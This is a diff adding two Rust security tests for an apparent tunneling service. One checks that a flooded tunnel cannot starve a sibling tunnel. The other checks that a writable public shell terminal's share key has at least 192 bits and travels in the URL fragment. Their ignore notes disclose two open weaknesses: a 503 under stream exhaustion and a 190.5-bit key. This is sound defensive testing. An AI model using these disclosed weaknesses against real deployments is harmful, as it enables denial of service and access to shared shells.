+
+/// ISO-Q2, S10, EXC-18. A tunnel's traffic can't take a sibling tunnel's share of the same agent:
+/// with every data stream of Mallory's one connection held by Eve's requests to `flooded`, another
+/// visitor's request to `sibling` is still answered. The control: it was answered before.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC candidate T06-1: 3.5 client addresses hold an agent connection's 224 data streams; its sibling tunnel answers 503 (EXC-18)"]
+async fn a_flooded_tunnel_leaves_its_sibling_on_the_same_agent_its_share() {
+    let f = flooded().await;
+    let before = f.sibling_app.hits();
+    let (s, body) = tokio::time::timeout(Duration::from_secs(30), get_from(&f.env, &f.sibling, "/", "198.51.100.21")).await.expect("an answer within 30 s");
+    assert!(
+        s == StatusCode::OK && f.sibling_app.hits() > before,
+        "with the agent's data streams held by Eve's requests to another tunnel, the sibling answered {s}: {}",
+        String::from_utf8_lossy(&body)
+    );
+}
+
+
+/// LR-33, `CLAUDE.md` "Secrets" (at least 192 bits). A writable web terminal's key, as the link
+/// `add` prints carries it, has at least 192 bits of randomness, and travels in the fragment, not
+/// the query. The control: the link has a key.
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+#[ignore = "SEC candidate T06-2: a writable terminal's key is 32 base62 characters, 190.5 bits"]
+async fn a_writable_terminals_key_has_at_least_192_bits() {
+    let env = Env::new(Tls::DevCa).await;
+    env.login().await;
+    let rw = env.cli_json(&["add", "--shell", "--write", "--public", "--name", "rw", "--json", "--", "/bin/sh"]).await;
+    let _ = env.cli(&["agent", "stop"]).await;
+    let url = rw["share_url"].as_str().unwrap_or_default();
+    let key = url.split_once("#k=").map(|(_, k)| k).unwrap_or_default();
+    assert!(!key.is_empty() && !url.contains('?'), "the control: a key in the fragment: {url}");
+    let alphabet = if key.bytes().all(|b| b.is_ascii_alphanumeric()) { 62f64 } else { 64f64 };
+    let bits = key.len() as f64 * alphabet.log2();
+    assert!(bits >= 192.0, "the key is {} characters of {alphabet}: {bits:.1} bits", key.len());
 }
